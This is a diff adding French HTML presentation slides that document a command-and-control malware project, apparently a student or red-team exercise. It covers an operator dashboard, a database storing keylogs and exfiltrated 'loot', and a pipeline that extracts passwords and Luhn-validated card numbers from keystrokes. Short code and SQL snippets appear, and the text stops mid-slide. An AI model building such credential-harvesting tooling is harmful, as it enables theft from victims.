+        <img src="circle4.png" alt="4ème Cercle L'Avarice" class="w-full h-full object-cover">
+      </div>
+      <div>
+        <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
+          <i data-lucide="layout-dashboard" class="w-7 h-7 text-primary animate-pulse"></i> 4ème Cercle — L'Avarice (Interface Graphique Qt6 &amp; Command Post)
+        </h2>
+        <p class="text-xs md:text-sm font-mono text-[#a0cfa6]">Poste de Commandement C2 Asynchrone (Basé sur <span class="text-accent">AUDIT_CYCLES.md</span> &amp; <span class="text-accent">SERVER.md</span>)</p>
+      </div>
+    </div>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1.5 rounded bg-[rgba(0,255,65,0.08)] hidden md:inline-block">
+      // CIRCLE_4 :: AVARICE_QT6_GUI
+    </span>
+  </div>
+
+  <!-- 1. TOUTE PREMIÈRE PLACE (TOP) : OBJECTIF CENTRAL DU CERCLE 4 (CARD GÉANTE & GRAND TEXTE) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,229,255,0.5)] bg-[rgba(2,14,20,0.95)] rounded-2xl shadow-[0_0_30px_rgba(0,229,255,0.25)]">
+    <h3 class="text-base md:text-lg font-bold text-accent mb-2 flex items-center gap-2 uppercase tracking-wider border-b border-[rgba(0,229,255,0.3)] pb-1.5">
+      <i data-lucide="target" class="w-5 h-5 text-accent animate-pulse"></i> Objectif Central du Cercle 4
+    </h3>
+    <p class="text-sm md:text-base text-[#c6f6cb] leading-relaxed font-sans font-medium">
+      Concevoir une interface graphique **Qt6 temps réel** (<code class="text-primary font-mono font-bold">MainWindow</code>) de niveau professionnel (~600 LOC) permettant de superviser la liste des agents connectés, d'exécuter des commandes à distance et d'analyser la télémétrie. Isolation multithread stricte : le serveur réseau C2 s'exécute dans un worker thread <code class="text-primary font-mono font-bold">QThread</code> dédié via signaux/slots <code class="text-accent font-mono">Qt::QueuedConnection</code> sans aucun blocage de l'UI. Intégration de 7 panneaux spécialisés, d'un radar d'animation et du suivi <code class="text-warn font-mono">m_agentConnectionCount</code> évitant les faux débranchements.
+    </p>
+  </div>
+
+  <!-- 2. DEUXIÈME PLACE : HERO SCHÉMA DU DASHBOARD QT6 & ARCHITECTURE SIGNAUX/SLOTS -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,255,65,0.5)] bg-[rgba(2,10,5,0.95)] rounded-2xl shadow-[0_0_35px_rgba(0,255,65,0.25)]">
+    <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center gap-2 uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+      <i data-lucide="monitor-dot" class="w-5 h-5 text-primary animate-pulse"></i> Schéma d'Architecture UI Qt6 &amp; Modèle Multithread Worker
+    </h3>
+    
+    <!-- Structure Visuelle du Dashboard C2 -->
+    <div class="grid grid-cols-1 md:grid-cols-3 gap-3.5 text-center font-mono mt-3">
+      
+      <div class="p-3.5 rounded-xl bg-[rgba(0,255,65,0.12)] border-2 border-[rgba(0,255,65,0.45)] shadow-[0_0_15px_rgba(0,255,65,0.2)]">
+        <i data-lucide="users" class="w-6 h-6 text-primary mx-auto mb-1.5"></i>
+        <div class="font-bold text-white text-xs md:text-sm mb-1">1. QListWidget Agents Active</div>
+        <p class="text-[11px] text-[#b0e2b6] leading-tight">
+          Liste dynamique des agents avec status <code class="text-primary font-bold">🟢 online / 🔴 offline</code>. Menu contextuel clic droit &amp; <code class="text-white font-bold">AgentCardDialog</code>.
+        </p>
+      </div>
+
+      <div class="p-3.5 rounded-xl bg-[rgba(0,229,255,0.12)] border-2 border-[rgba(0,229,255,0.45)] shadow-[0_0_15px_rgba(0,229,255,0.2)]">
+        <i data-lucide="cpu" class="w-6 h-6 text-accent mx-auto mb-1.5 animate-pulse"></i>
+        <div class="font-bold text-accent text-xs md:text-sm mb-1">2. Worker QThread Isolation</div>
+        <p class="text-[11px] text-[#a0e2f5] leading-tight">
+          <code class="text-accent font-bold">Server::run()</code> sur <code class="text-accent font-bold">QThread</code>. Signaux inter-threads <code class="text-white font-bold">Qt::QueuedConnection</code> sans freeze d'interface.
+        </p>
+      </div>
+
+      <div class="p-3.5 rounded-xl bg-[rgba(255,183,0,0.12)] border-2 border-[rgba(255,183,0,0.45)] shadow-[0_0_15px_rgba(255,183,0,0.2)]">
+        <i data-lucide="layout-grid" class="w-6 h-6 text-warn mx-auto mb-1.5"></i>
+        <div class="font-bold text-warn text-xs md:text-sm mb-1">3. 7 Panneaux Spécialisés</div>
+        <p class="text-[11px] text-[#f5e6a0] leading-tight">
+          Onglets d'administration C2 : Télémétrie, Keylogs, Intel Extraction, Injection TCC, Propagation &amp; Media Loot.
+        </p>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- 3. TROISIÈME PLACE : CARD LISTE DES 5 COMPOSANTS UI MAJEURS LIVRÉS (~2500 LOC) -->
+  <div class="max-w-5xl mx-auto w-full">
+    <div class="glass-panel p-4 border-2 border-[rgba(0,255,65,0.45)] bg-[rgba(4,14,8,0.95)] rounded-2xl shadow-[0_0_25px_rgba(0,255,65,0.2)]">
+      <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+        <span><i data-lucide="package-check" class="w-5 h-5 text-primary inline mr-1.5"></i> 5 Composants Clé du Dashboard C2 Qt6 (~2500 LOC)</span>
+        <span class="text-xs md:text-sm text-accent font-bold">100% CONFORME ✓</span>
+      </h3>
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-2.5 text-xs md:text-sm text-white/95">
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-primary font-bold">MainWindow.cpp</code> : Dashboard principal (~600 LOC), radar de scan &amp; QSplitter</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,229,255,0.06)] border border-[rgba(0,229,255,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-accent shrink-0"></i> <span><code class="text-accent font-bold">7 Specialized Panels</code> : Telemetry, Keylog, Intelligence, Injection, Media, Propagation, Stream</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(255,183,0,0.06)] border border-[rgba(255,183,0,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-warn shrink-0"></i> <span><code class="text-warn font-bold">QThread Worker Isolation</code> : Boucle réseau C2 déportée sans blocage de l'événementiel Qt6</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(168,85,247,0.06)] border border-[rgba(168,85,247,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-purple-400 shrink-0"></i> <span><code class="text-purple-400 font-bold">QSS Dark Design System</code> : Thème sombre Matrix/Hacking via `StyleSheets.hpp`</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)] col-span-1 md:col-span-2"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-[#a0cfa6] font-bold">Multi-Connection Tracking</code> : `m_agentConnectionCount` par UUID prévenant le faux statut hors-ligne</span></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 4. QUATRIÈME PLACE : SNIPPETS COMPACTS (Gauche) + PREUVES DE TESTS (Droite) -->
+  <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+    
+    <!-- Code Snippets Complete & Compacts avec Scroll Interne -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,229,255,0.35)] bg-[rgba(2,10,16,0.9)] rounded-xl">
+      <h3 class="text-xs font-bold text-accent mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,229,255,0.2)] pb-1">
+        <span><i data-lucide="code-2" class="w-3.5 h-3.5 text-accent inline mr-1"></i> Déclaration Class MainWindow &amp; QThread</span>
+        <span class="text-[9.5px] text-[#a0cfa6]">server/include/ui/MainWindow.hpp</span>
+      </h3>
+
+      <div class="space-y-1.5 max-h-[140px] overflow-auto custom-scrollbar pr-1">
+        <!-- Full Class Declaration snippet -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-accent mb-1">Architecture MainWindow Qt6 (Signaux / Slots)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>class MainWindow : public QMainWindow {
+    Q_OBJECT
+public:
+    explicit MainWindow(Server* server, QWidget* parent = nullptr);
+private slots:
+    void onAgentConnected(const QString&amp; ip, const QString&amp; info);
+    void onAgentDisconnected(const QString&amp; ip);
+    void onShellOutputReceived(const QString&amp; ip, const QString&amp; out);
+    void onKeylogReceived(const QString&amp; ip, const QString&amp; data);
+private:
+    Server* m_server;
+    QListWidget* m_agentList;
+    QTabWidget* m_tabWidget;
+};</code></pre>
+        </div>
+
+        <!-- Implementation Threading -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-primary mb-1">Lancement du Worker Server sur QThread (`main.cpp`)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>QThread workerThread;
+server.moveToThread(&amp;workerThread);
+QObject::connect(&amp;workerThread, &amp;QThread::started, &amp;server, &amp;Server::run);
+workerThread.start();</code></pre>
+        </div>
+      </div>
+    </div>
+
+    <!-- Preuves de Tests Audités (5 Suites Validées) -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,255,65,0.35)] bg-[rgba(4,12,7,0.85)] rounded-xl flex flex-col justify-between">
+      <h3 class="text-xs font-bold text-primary mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.2)] pb-1">
+        <span><i data-lucide="shield-check" class="w-3.5 h-3.5 text-primary inline mr-1"></i> Preuves de Tests Audités</span>
+        <span class="text-primary font-bold text-[10px]">ALL PASS ✓</span>
+      </h3>
+
+      <div class="grid grid-cols-2 gap-1.5 text-[9.5px]">
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">1. test_server_constructors</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">2. test_server_start</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,229,255,0.08)] border border-[rgba(0,229,255,0.25)] text-white">
+          <span class="text-accent font-bold">3. test_server_disconnect</span> <span class="text-accent font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(255,183,0,0.08)] border border-[rgba(255,183,0,0.25)] text-white">
+          <span class="text-warn font-bold">4. test_gui_signal_bridge</span> <span class="text-warn font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(168,85,247,0.08)] border border-[rgba(168,85,247,0.25)] text-white col-span-2 text-center">
+          <span class="text-purple-400 font-bold">5. test_agent_connection_counter</span> <span class="text-purple-400 font-bold">✓ PASS</span>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 10 : CERCLE 5 — LA COLÈRE (DATABASE & FORENSIC PERSISTENCE) ═══════════ -->
+<section data-background="#020403" class="slide-architecture">
+<div class="relative z-10 max-w-6xl mx-auto text-left font-mono space-y-4 max-h-[660px] overflow-y-auto custom-scrollbar pr-2">
+  
+  <!-- En-tête de Diapositive : Image Agrandie & Visible à côté du Titre du Cercle 5 -->
+  <div class="flex items-center justify-between border-b border-[rgba(0,255,65,0.35)] pb-2.5 gap-4">
+    <div class="flex items-center gap-4">
+      <!-- Vignette d'image VRAIMENT GRANDE et bien visible (112px / 128px) du Cercle 5 -->
+      <div class="w-28 h-28 md:w-32 md:h-32 rounded-full border-2 border-primary overflow-hidden shrink-0 shadow-[0_0_40px_#00ff41]">
+        <img src="circle5.png" alt="5ème Cercle La Colère" class="w-full h-full object-cover">
+      </div>
+      <div>
+        <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
+          <i data-lucide="database" class="w-7 h-7 text-primary animate-pulse"></i> 5ème Cercle — La Colère (Database &amp; Forensic Persistence)
+        </h2>
+        <p class="text-xs md:text-sm font-mono text-[#a0cfa6]">Stockage PostgreSQL 16 &amp; Empreinte Numérique Hardware (Basé sur <span class="text-accent">AUDIT_CYCLES.md</span> &amp; <span class="text-accent">DATABASE.md</span>)</p>
+      </div>
+    </div>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1.5 rounded bg-[rgba(0,255,65,0.08)] hidden md:inline-block">
+      // CIRCLE_5 :: WRATH_DATABASE_FORENSICS
+    </span>
+  </div>
+
+  <!-- 1. TOUTE PREMIÈRE PLACE (TOP) : OBJECTIF CENTRAL DU CERCLE 5 (CARD GÉANTE & GRAND TEXTE) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,229,255,0.5)] bg-[rgba(2,14,20,0.95)] rounded-2xl shadow-[0_0_30px_rgba(0,229,255,0.25)]">
+    <h3 class="text-base md:text-lg font-bold text-accent mb-2 flex items-center gap-2 uppercase tracking-wider border-b border-[rgba(0,229,255,0.3)] pb-1.5">
+      <i data-lucide="target" class="w-5 h-5 text-accent animate-pulse"></i> Objectif Central du Cercle 5
+    </h3>
+    <p class="text-sm md:text-base text-[#c6f6cb] leading-relaxed font-sans font-medium">
+      Fournir une couche de **Persistance &amp; Analyse Forensic** via la base de données relationnelle **PostgreSQL 16** (avec fallback automatique **SQLite** en CI/TDD) via la classe Singleton <code class="text-primary font-mono font-bold">Inferno_Database</code>. Garantir l'enregistrement des agents par **fingerprinting matériel UUID unique** (macOS <code class="text-accent font-mono">IOPlatformSerialNumber</code>, Win <code class="text-accent font-mono">MachineGuid</code>, Linux <code class="text-accent font-mono">/etc/machine-id</code>), la mise à jour réactive via <code class="text-primary font-mono">ON CONFLICT (uuid) DO UPDATE</code>, la déduplication contextuelle des sous-chaînes dans <code class="text-warn font-mono">logIntelligence()</code> et le stockage d'exfiltration binaires <code class="text-purple-400 font-mono">BYTEA / BLOB</code>.
+    </p>
+  </div>
+
+  <!-- 2. DEUXIÈME PLACE : HERO SCHÉMA DU SCHÉMA RELATIONNEL (5 TABLES POSTGRESQL) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,255,65,0.5)] bg-[rgba(2,10,5,0.95)] rounded-2xl shadow-[0_0_35px_rgba(0,255,65,0.25)]">
+    <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center gap-2 uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+      <i data-lucide="git-branch" class="w-5 h-5 text-primary animate-pulse"></i> Schéma Relationnel 5 Tables PostgreSQL 16
+    </h3>
+    
+    <!-- Relational Schema Diagram Flow -->
+    <div class="grid grid-cols-1 md:grid-cols-5 gap-2 text-center font-mono mt-3">
+      
+      <div class="p-2.5 rounded-xl bg-[rgba(0,255,65,0.12)] border border-[rgba(0,255,65,0.45)]">
+        <i data-lucide="fingerprint" class="w-4 h-4 text-primary mx-auto mb-1"></i>
+        <div class="font-bold text-white text-[11px] mb-1">agents</div>
+        <p class="text-[9.5px] text-[#b0e2b6] leading-tight">
+          <code class="text-primary font-bold">uuid (PK)</code>, ip, hostname, os_info, is_online
+        </p>
+      </div>
+
+      <div class="p-2.5 rounded-xl bg-[rgba(0,229,255,0.12)] border border-[rgba(0,229,255,0.45)]">
+        <i data-lucide="activity" class="w-4 h-4 text-accent mx-auto mb-1"></i>
+        <div class="font-bold text-accent text-[11px] mb-1">telemetry</div>
+        <p class="text-[9.5px] text-[#a0e2f5] leading-tight">
+          agent_uuid (FK), type (<code class="text-white">SHELL/PROC</code>), content
+        </p>
+      </div>
+
+      <div class="p-2.5 rounded-xl bg-[rgba(255,183,0,0.12)] border border-[rgba(255,183,0,0.45)]">
+        <i data-lucide="keyboard" class="w-4 h-4 text-warn mx-auto mb-1"></i>
+        <div class="font-bold text-warn text-[11px] mb-1">keylogs</div>
+        <p class="text-[9.5px] text-[#f5e6a0] leading-tight">
+          agent_id (FK), data (TEXT keystrokes), timestamp
+        </p>
+      </div>
+
+      <div class="p-2.5 rounded-xl bg-[rgba(168,85,247,0.12)] border border-[rgba(168,85,247,0.45)]">
+        <i data-lucide="file-binary" class="w-4 h-4 text-purple-400 mx-auto mb-1"></i>
+        <div class="font-bold text-purple-300 text-[11px] mb-1">loot</div>
+        <p class="text-[9.5px] text-purple-200 leading-tight">
+          agent_id (FK), filename, content (<code class="text-purple-400 font-bold">BYTEA</code>)
+        </p>
+      </div>
+
+      <div class="p-2.5 rounded-xl bg-[rgba(239,68,68,0.12)] border border-[rgba(239,68,68,0.45)]">
+        <i data-lucide="brain" class="w-4 h-4 text-red-400 mx-auto mb-1"></i>
+        <div class="font-bold text-red-300 text-[11px] mb-1">intelligence</div>
+        <p class="text-[9.5px] text-red-200 leading-tight">
+          agent_uuid (FK), data_type, value (<code class="text-red-400 font-bold">UNIQUE</code>)
+        </p>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- 3. TROISIÈME PLACE : CARD LISTE DES 5 COMPOSANTS & FONCTIONNALITÉS LIVRÉS (~1800 LOC) -->
+  <div class="max-w-5xl mx-auto w-full">
+    <div class="glass-panel p-4 border-2 border-[rgba(0,255,65,0.45)] bg-[rgba(4,14,8,0.95)] rounded-2xl shadow-[0_0_25px_rgba(0,255,65,0.2)]">
+      <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+        <span><i data-lucide="package-check" class="w-5 h-5 text-primary inline mr-1.5"></i> 5 Piliers Forensic de la Couche Base de Données (~1800 LOC)</span>
+        <span class="text-xs md:text-sm text-accent font-bold">100% CONFORME ✓</span>
+      </h3>
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-2.5 text-xs md:text-sm text-white/95">
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-primary font-bold">Inferno_Database Singleton</code> : Driver `QPSQL` PostgreSQL 16 &amp; Fallback `QSQLITE`</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,229,255,0.06)] border border-[rgba(0,229,255,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-accent shrink-0"></i> <span><code class="text-accent font-bold">Hardware UUID Fingerprint</code> : IOPlatformSerialNumber / MachineGuid / machine-id</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(255,183,0,0.06)] border border-[rgba(255,183,0,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-warn shrink-0"></i> <span><code class="text-warn font-bold">UPSERT Statement</code> : `ON CONFLICT (uuid) DO UPDATE` met à jour IP et last_seen</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(168,85,247,0.06)] border border-[rgba(168,85,247,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-purple-400 shrink-0"></i> <span><code class="text-purple-400 font-bold">Binary Exfiltration (BYTEA)</code> : Stockage binaire direct des captures d'écran dans `loot`</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)] col-span-1 md:col-span-2"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-[#a0cfa6] font-bold">Substring Deduplication</code> : Fusion intelligente des sous-chaînes dans `logIntelligence()`</span></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 4. QUATRIÈME PLACE : SNIPPETS COMPACTS (Gauche) + PREUVES DE TESTS (Droite) -->
+  <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+    
+    <!-- Code Snippets Complete & Compacts avec Scroll Interne -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,229,255,0.35)] bg-[rgba(2,10,16,0.9)] rounded-xl">
+      <h3 class="text-xs font-bold text-accent mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,229,255,0.2)] pb-1">
+        <span><i data-lucide="code-2" class="w-3.5 h-3.5 text-accent inline mr-1"></i> Déclaration Singleton &amp; Requête UPSERT</span>
+        <span class="text-[9.5px] text-[#a0cfa6]">server/src/database/Inferno_Database.cpp</span>
+      </h3>
+
+      <div class="space-y-1.5 max-h-[140px] overflow-auto custom-scrollbar pr-1">
+        <!-- Singleton & SQL UPSERT snippet -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-accent mb-1">Requête SQL UPSERT Enregistrement Agent</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>INSERT INTO agents (uuid, ip_address, hostname, os_info, last_seen, is_online)
+VALUES ($1, $2, $3, $4, CURRENT_TIMESTAMP, TRUE)
+ON CONFLICT (uuid) DO UPDATE SET
+    ip_address = EXCLUDED.ip_address,
+    hostname = EXCLUDED.hostname,
+    os_info = EXCLUDED.os_info,
+    last_seen = EXCLUDED.last_seen,
+    is_online = EXCLUDED.is_online;</code></pre>
+        </div>
+
+        <!-- Binary BYTEA Storage snippet -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-primary mb-1">Persistance Binaire Exfiltration (`logLoot`)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>bool Inferno_Database::logLoot(const QString&amp; uuid, const QString&amp; name, const QString&amp; type, const QByteArray&amp; data) {
+    QSqlQuery q; q.prepare("INSERT INTO loot (agent_id, filename, file_type, content) VALUES (:aid, :f, :t, :c)");
+    q.bindValue(":c", data); return q.exec();
+}</code></pre>
+        </div>
+      </div>
+    </div>
+
+    <!-- Preuves de Tests Audités (5 Suites Validées) -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,255,65,0.35)] bg-[rgba(4,12,7,0.85)] rounded-xl flex flex-col justify-between">
+      <h3 class="text-xs font-bold text-primary mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.2)] pb-1">
+        <span><i data-lucide="shield-check" class="w-3.5 h-3.5 text-primary inline mr-1"></i> Preuves de Tests Audités (database_test)</span>
+        <span class="text-primary font-bold text-[10px]">ALL PASS ✓</span>
+      </h3>
+
+      <div class="grid grid-cols-2 gap-1.5 text-[9.5px]">
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">1. Database PostgreSQL 16 Init</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">2. Agent Registration (UUID UPSERT)</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,229,255,0.08)] border border-[rgba(0,229,255,0.25)] text-white">
+          <span class="text-accent font-bold">3. Telemetry &amp; Keylog History</span> <span class="text-accent font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(255,183,0,0.08)] border border-[rgba(255,183,0,0.25)] text-white">
+          <span class="text-warn font-bold">4. Loot (BYTEA/BLOB) Storage</span> <span class="text-warn font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(168,85,247,0.08)] border border-[rgba(168,85,247,0.25)] text-white col-span-2 text-center">
+          <span class="text-purple-400 font-bold">5. Multithreaded Database Reads</span> <span class="text-purple-400 font-bold">✓ PASS</span>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 11 : CERCLE 6 — L'HÉRÉSIE (INTELLIGENCE ANALYSIS & DATA EXTRACTION) ═══════════ -->
+<section data-background="#020403" class="slide-architecture">
+<div class="relative z-10 max-w-6xl mx-auto text-left font-mono space-y-4 max-h-[660px] overflow-y-auto custom-scrollbar pr-2">
+  
+  <!-- En-tête de Diapositive : Image Agrandie & Visible à côté du Titre du Cercle 6 -->
+  <div class="flex items-center justify-between border-b border-[rgba(0,255,65,0.35)] pb-2.5 gap-4">
+    <div class="flex items-center gap-4">
+      <!-- Vignette d'image VRAIMENT GRANDE et bien visible (112px / 128px) du Cercle 6 -->
+      <div class="w-28 h-28 md:w-32 md:h-32 rounded-full border-2 border-primary overflow-hidden shrink-0 shadow-[0_0_40px_#00ff41]">
+        <img src="circle6.png" alt="6ème Cercle L'Hérésie" class="w-full h-full object-cover">
+      </div>
+      <div>
+        <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
+          <i data-lucide="brain" class="w-7 h-7 text-primary animate-pulse"></i> 6ème Cercle — L'Hérésie (Intelligence Analysis &amp; Data Extraction)
+        </h2>
+        <p class="text-xs md:text-sm font-mono text-[#a0cfa6]">Analyse Forensic temps réel &amp; Extraction Automatique (Basé sur <span class="text-accent">AUDIT_CYCLES.md</span>)</p>
+      </div>
+    </div>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1.5 rounded bg-[rgba(0,255,65,0.08)] hidden md:inline-block">
+      // CIRCLE_6 :: HERESY_INTEL_ANALYSIS
+    </span>
+  </div>
+
+  <!-- 1. TOUTE PREMIÈRE PLACE (TOP) : OBJECTIF CENTRAL DU CERCLE 6 (CARD GÉANTE & GRAND TEXTE) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,229,255,0.5)] bg-[rgba(2,14,20,0.95)] rounded-2xl shadow-[0_0_30px_rgba(0,229,255,0.25)]">
+    <h3 class="text-base md:text-lg font-bold text-accent mb-2 flex items-center gap-2 uppercase tracking-wider border-b border-[rgba(0,229,255,0.3)] pb-1.5">
+      <i data-lucide="target" class="w-5 h-5 text-accent animate-pulse"></i> Objectif Central du Cercle 6
+    </h3>
+    <p class="text-sm md:text-base text-[#c6f6cb] leading-relaxed font-sans font-medium">
+      Concevoir un pipeline d'analyse de données forensic en temps réel (<code class="text-primary font-mono font-bold">IntelAnalysisService</code>) capable de transformer le flux brut de frappes clavier et de télémétrie en **données d'intelligence classifiées**. Filtrage des effacements Backspace pour reconstituerfidèlement les frappes, extraction d'emails RFC, numéros de téléphone avec élimination des faux-positifs, détection des identifiants/mots de passe par heuristique contextuelle <code class="text-accent font-mono">[TAB]credential[ENTER]</code>, validation stricte des cartes bancaires par **Algorithme de Luhn** et déduplication intelligente des sous-chaînes.
+    </p>
+  </div>
+
+  <!-- 2. DEUXIÈME PLACE : HERO SCHÉMA DU PIPELINE FORENSIC (DATA PIPELINE FLOW) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,255,65,0.5)] bg-[rgba(2,10,5,0.95)] rounded-2xl shadow-[0_0_35px_rgba(0,255,65,0.25)]">
+    <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center gap-2 uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+      <i data-lucide="workflow" class="w-5 h-5 text-primary animate-pulse"></i> Schéma du Pipeline d'Analyse &amp; Moteurs d'Extraction
+    </h3>
+    
+    <!-- Visual Pipeline Flow Grid -->
+    <div class="grid grid-cols-1 md:grid-cols-5 gap-2.5 text-center font-mono mt-3">
+      
+      <div class="p-3 rounded-xl bg-[rgba(0,255,65,0.1)] border border-[rgba(0,255,65,0.4)]">
+        <i data-lucide="keyboard" class="w-5 h-5 text-primary mx-auto mb-1"></i>
+        <div class="font-bold text-white text-xs mb-1">1. Keylog Buffer</div>
+        <p class="text-[10.5px] text-[#b0e2b6] leading-tight">
+          Flux brut PONG ➔ Filtrage des touches <code class="text-primary font-bold">Backspace [0x08]</code>
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(0,229,255,0.1)] border border-[rgba(0,229,255,0.4)]">
+        <i data-lucide="mail" class="w-5 h-5 text-accent mx-auto mb-1"></i>
+        <div class="font-bold text-accent text-xs mb-1">2. Regex Email</div>
+        <p class="text-[10.5px] text-[#a0e2f5] leading-tight">
+          Regex RFC-compliant ➔ Capture adresses email valides
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(255,183,0,0.1)] border border-[rgba(255,183,0,0.4)]">
+        <i data-lucide="credit-card" class="w-5 h-5 text-warn mx-auto mb-1"></i>
+        <div class="font-bold text-warn text-xs mb-1">3. Luhn Algorithm</div>
+        <p class="text-[10.5px] text-[#f5e6a0] leading-tight">
+          Somme de contrôle Luhn ➔ Validation cartes bancaires
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(168,85,247,0.1)] border border-[rgba(168,85,247,0.4)]">
+        <i data-lucide="key-round" class="w-5 h-5 text-purple-400 mx-auto mb-1"></i>
+        <div class="font-bold text-purple-300 text-xs mb-1">4. Heuristique Pass</div>
+        <p class="text-[10.5px] text-purple-200 leading-tight">
+          Séquence <code class="text-purple-400 font-bold">[TAB]pass[ENTER]</code> ➔ Capture identifiants
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(239,68,68,0.1)] border border-[rgba(239,68,68,0.4)]">
+        <i data-lucide="database" class="w-5 h-5 text-red-400 mx-auto mb-1"></i>
+        <div class="font-bold text-red-300 text-xs mb-1">5. Substring Dedup</div>
